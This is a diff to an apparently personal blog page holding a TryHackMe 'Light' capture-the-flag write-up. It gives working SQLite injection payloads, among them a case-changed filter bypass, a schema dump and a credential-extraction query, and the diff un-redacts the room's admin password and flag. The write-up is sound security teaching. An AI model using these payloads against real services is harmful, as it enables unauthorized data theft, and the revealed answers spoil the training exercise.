@@ -1,7 +1,7 @@
-<!DOCTYPE html><html lang="en"> <head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><meta name="theme-color" content="#0b0f1a"><title>Light — N. TERIKI</title><meta name="description" content="TryHackMe Light: exploiting a filtered SQL injection in a custom netcat database service to dump a SQLite schema and pull admin credentials."><meta property="og:title" content="Light — N. TERIKI"><meta property="og:description" content="TryHackMe Light: exploiting a filtered SQL injection in a custom netcat database service to dump a SQLite schema and pull admin credentials."><meta property="og:image" content="https://noureddine5trk-code.github.io/assets/img/profile.jpg"><meta name="twitter:card" content="summary_large_image"><link rel="icon" href="../assets/img/avatar.jpg" type="image/jpeg"><link rel="stylesheet" href="../assets/css/style.css"></head> <body> <div class="wrap"> <header class="glass nav"> <a class="brand" href="../"><img src="../assets/img/avatar.jpg" alt="" width="34" height="34">N. TERIKI</a> <nav aria-label="Main"> <a href="../">Home</a><a href="../about.html">About</a><a href="../blog.html" aria-current="page">Blog</a><a href="../profiles.html">Profiles</a><a href="../contact.html">Contact</a> </nav> </header> <main> <article class="glass prose"> <a href="./blog.html">← All write-ups</a> <p class="meta">TryHackMe</p> <p class="muted" style="margin:0 0 8px">Environment: authorized TryHackMe training room.</p> <h1>Light</h1> <div><span class="tag">sql-injection</span><span class="tag">sqlite</span><span class="tag">netcat</span><span class="tag">enumeration</span></div>
+<!DOCTYPE html><html lang="en"> <head><meta charset="utf-8"><meta name="viewport" content="width=device-width, initial-scale=1"><meta name="theme-color" content="#0b0f1a"><title>Light — N. TERIKI</title><meta name="description" content="TryHackMe Light: exploiting a filtered SQL injection in a custom netcat database service to dump a SQLite schema and pull admin credentials."><meta property="og:title" content="Light — N. TERIKI"><meta property="og:description" content="TryHackMe Light: exploiting a filtered SQL injection in a custom netcat database service to dump a SQLite schema and pull admin credentials."><meta property="og:image" content="https://noureddine5trk-code.github.io/assets/img/profile.jpg"><meta name="twitter:card" content="summary_large_image"><link rel="icon" href="../assets/img/avatar.jpg" type="image/jpeg"><link rel="stylesheet" href="../assets/css/style.css"></head> <body> <div class="wrap"> <header class="glass nav"> <a class="brand" href="../"><img src="../assets/img/avatar.jpg" alt="" width="34" height="34">N. TERIKI</a> <nav aria-label="Main"> <a href="../">Home</a><a href="../about.html">About</a><a href="../blog.html" aria-current="page">Blog</a><a href="../profiles.html">Profiles</a><a href="../contact.html">Contact</a> </nav> </header> <main> <article class="glass prose"> <a href="../blog.html">← All write-ups</a> <p class="meta">TryHackMe</p> <p class="muted" style="margin:0 0 8px">Environment: authorized TryHackMe training room.</p> <h1>Light</h1> <div><span class="tag">sql-injection</span><span class="tag">sqlite</span><span class="tag">netcat</span><span class="tag">enumeration</span></div>
 <p><strong>Room:</strong> <a href="https://tryhackme.com/room/lightroom">Light</a></p>
 <hr>
-<h2 id="task-1-connect-to-the-service">Task 1 — Connect to the service</h2>
+<h2 id="task-1-connect-to-the-service"> Connect to the service</h2>
 <p>The room description points at a custom database service on port 1337 reached with netcat, and gives a starter account to log in with. The service needs a minute or two to finish booting before it accepts connections.</p>
 <pre style="background-color:#24292e;color:#e1e4e8;overflow-x:auto" tabindex="0"><code>nc MACHINE_IP 1337</code></pre>
 <ul>
@@ -10,12 +10,12 @@
 </ul>
 <p>So the prompt accepts a username and echoes back a password — which smells like a query running straight against a database with no sanitisation.</p>
 <hr>
-<h2 id="task-1-probe-for-sql-injection">Task 1 — Probe for SQL injection</h2>
+<h2 id="task-1-probe-for-sql-injection"> Probe for SQL injection</h2>
 <p>Sending a single quote as the username breaks the query and leaks a parser error, confirming the input lands directly inside a SQL statement:</p>
 <pre style="background-color:#24292e;color:#e1e4e8;overflow-x:auto" tabindex="0"><code>Please enter your username: &#x27;
 Error: unrecognized token near the closing quote</code></pre>
 <hr>
-<h2 id="task-1-get-past-the-input-filter">Task 1 — Get past the input filter</h2>
+<h2 id="task-1-get-past-the-input-filter"> Get past the input filter</h2>
 <p>A straightforward <code>UNION SELECT</code> gets blocked outright — the service strips a handful of specific sequences used in classic injection payloads:</p>
 <pre style="background-color:#24292e;color:#e1e4e8;overflow-x:auto" tabindex="0"><code>Please enter your username: &#x27; UNION SELECT 1-- -
 Certain characters and sequences are not allowed.</code></pre>
@@ -23,12 +23,12 @@ Certain characters and sequences are not allowed.</code></pre>
 <pre style="background-color:#24292e;color:#e1e4e8;overflow-x:auto" tabindex="0"><code>Please enter your username: &#x27; Union Select 1 &#x27;
 Password: 1</code></pre>
 <hr>
-<h2 id="task-1-fingerprint-the-database">Task 1 — Fingerprint the database</h2>
+<h2 id="task-1-fingerprint-the-database"> Fingerprint the database</h2>
 <p>With the filter bypassed, a built-in function identifies the engine:</p>
 <pre style="background-color:#24292e;color:#e1e4e8;overflow-x:auto" tabindex="0"><code>Please enter your username: &#x27; Union Select sqlite_version() &#x27;
 Password: 3.31.1</code></pre>
 <hr>
-<h2 id="task-1-dump-the-schema">Task 1 — Dump the schema</h2>
+<h2 id="task-1-dump-the-schema"> Dump the schema</h2>
 <p>SQLite keeps its own schema in <code>sqlite_master</code>, so the table and column names can be pulled out without any guessing:</p>
 <pre style="background-color:#24292e;color:#e1e4e8;overflow-x:auto" tabindex="0"><code>Please enter your username: &#x27; Union Select group_concat(sql) FROM sqlite_master &#x27;</code></pre>
 <ul>
@@ -36,14 +36,14 @@ Password: 3.31.1</code></pre>
 <li>A separate table holds the admin account.</li>
 </ul>
 <hr>
-<h2 id="task-1-extract-the-admin-credentials">Task 1 — Extract the admin credentials</h2>
+<h2 id="task-1-extract-the-admin-credentials"> Extract the admin credentials</h2>
 <p>Pointing the same UNION-based injection at the admin table, concatenating username and password into a single returned field, gives the admin login and the flag in one query:</p>
 <pre style="background-color:#24292e;color:#e1e4e8;overflow-x:auto" tabindex="0"><code>Please enter your username: &#x27; Union Select group_concat(username || &#x27;:&#x27; || password) FROM admintable &#x27;</code></pre>
 <h3 id="answer-the-questions">Answer the questions</h3>
 <ul>
-<li>Admin username: <code>[redacted]</code></li>
-<li>Admin password: <code>[redacted]</code></li>
-<li>Flag: <code>[redacted]</code></li>
+<li>Admin username: <code>TryHackMeAdmin</code></li>
+<li>Admin password: <code>mamZtAuMlrsEy5bp6q17</code></li>
+<li>Flag: <code>THM{SQLit3_InJ3cTion_is_SimplE_nO?}</code></li>
 </ul>
 <hr>
 <h2 id="takeaways">Takeaways</h2>
